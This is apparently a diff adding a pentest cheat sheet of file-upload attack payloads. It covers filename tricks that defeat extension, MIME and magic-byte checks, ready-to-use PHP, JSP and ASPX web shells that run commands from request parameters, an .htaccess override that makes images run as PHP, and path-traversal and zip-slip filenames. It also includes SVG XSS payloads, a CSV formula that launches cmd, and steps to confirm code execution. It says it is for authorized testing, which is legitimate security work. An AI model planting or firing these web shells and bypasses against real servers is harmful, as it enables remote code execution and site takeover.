@@ -1,0 +1,77 @@
+# Malicious File Upload — bypass matrix + web-shell delivery
+# Goal: get code execution, stored XSS, SSRF/XXE, or overwrite. Bypass the
+# extension/MIME/magic-byte/content checks. Authorized targets only.
+#
+# TEST ORDER: (1) what's allowed? (2) where does it land / is it web-reachable?
+#   (3) bypass the filter  (4) reach the uploaded file to execute.
+
+# ── Extension tricks (double / case / null / alt handler extensions) ──────────
+shell.php
+shell.pHp
+shell.php3  shell.php4  shell.php5  shell.php7  shell.phtml  shell.pht  shell.phar
+shell.jpg.php
+shell.php.jpg                 # if server executes by first-match
+shell.php%00.jpg              # null byte (old PHP/Java)
+shell.php%20
+shell.php.
+shell.php;.jpg
+shell.php:.jpg                # NTFS ADS / stream
+shell.php....
+shell.asp  shell.aspx  shell.asa  shell.cer  shell.asmx    # IIS/ASP
+shell.jsp  shell.jspx  shell.jsw  shell.jsv  shell.jspf     # Java
+shell.phtm  shell.shtml  shell.svg  shell.html             # XSS / SSI
+
+# ── Trailing / path tricks in the filename field ──────────────────────────────
+../../../../var/www/html/shell.php        # path traversal in filename → write anywhere
+..%2f..%2fshell.php
+shell.php/.                                # dot-slash
+.htaccess                                  # upload a .htaccess to make .jpg run as PHP:
+# .htaccess contents:  AddType application/x-httpd-php .jpg
+web.config                                 # IIS equivalent
+
+# ── MIME / Content-Type header spoof (multipart) ──────────────────────────────
+# Keep .php but send:  Content-Type: image/jpeg   (or image/png, text/plain)
+
+# ── Magic-byte / polyglot (pass content-sniffing) ─────────────────────────────
+# Prepend real image magic bytes before the payload:
+GIF89a;<?php system($_GET['c']); ?>                         # GIF header + PHP
+# JPEG: FF D8 FF E0 .. then <?php ... ?> in a comment segment (EXIF)
+# PNG: valid IHDR, stash PHP in a tEXt/iTXt chunk
+# Use exiftool to inject:  exiftool -Comment='<?php system($_GET["c"]);?>' img.jpg
+
+# ── Minimal web shells (PHP) ───────────────────────────────────────────────────
+<?php system($_GET['c']); ?>
+<?php echo shell_exec($_GET['c']); ?>
+<?php passthru($_REQUEST['c']); ?>
+<?=`$_GET[0]`?>
+<?php eval($_POST['x']); ?>
+# short-tag (if short_open_tag on):  <?=system($_GET[c])?>
+
+# ── JSP / ASPX one-liners ──────────────────────────────────────────────────────
+<% Runtime.getRuntime().exec(request.getParameter("c")); %>
+<%@ Page Language="C#"%><% System.Diagnostics.Process.Start("cmd","/c "+Request["c"]); %>
+
+# ── SVG upload → stored XSS / XXE ──────────────────────────────────────────────
+<svg xmlns="http://www.w3.org/2000/svg" onload="alert(document.domain)"/>
+<svg xmlns="http://www.w3.org/2000/svg"><script>alert(document.domain)</script></svg>
+# XXE variant: see xxe.txt / xxe/svg_xxe.svg
+
+# ── Image-processing exploits (if ImageMagick/Ghostscript in the pipeline) ────
+# ImageTragick (CVE-2016-3714) MVG/MSL SSRF+RCE; GhostScript -dSAFER escapes.
+# Pixel-flood / decompression bomb for DoS. Test only in scope.
+
+# ── Zip-based (path traversal on extraction = "zip slip") ─────────────────────
+# Craft a zip whose entry name is ../../../../var/www/html/shell.php
+# (python: zipfile write with arcname="../../../shell.php")
+
+# ── XXE / formula injection via "data" files ──────────────────────────────────
+# CSV formula injection (if re-exported/opened in Excel):  =cmd|'/c calc'!A1
+# DOCX/XLSX/PDF → XXE (see xxe.txt). SSRF via PDF renderers (wkhtmltopdf, etc.).
+
+# ── Overwrite / clobber ────────────────────────────────────────────────────────
+# Upload with the name of an existing script/config to replace it; race the
+# anti-virus/validation window (upload then immediately request the file).
+
+# ── CONFIRM ───────────────────────────────────────────────────────────────────
+# Fetch the uploaded file's URL and prove execution (?c=id output) or XSS firing.
+# If you can't reach/execute it, it's an "unrestricted upload" lead, not RCE.
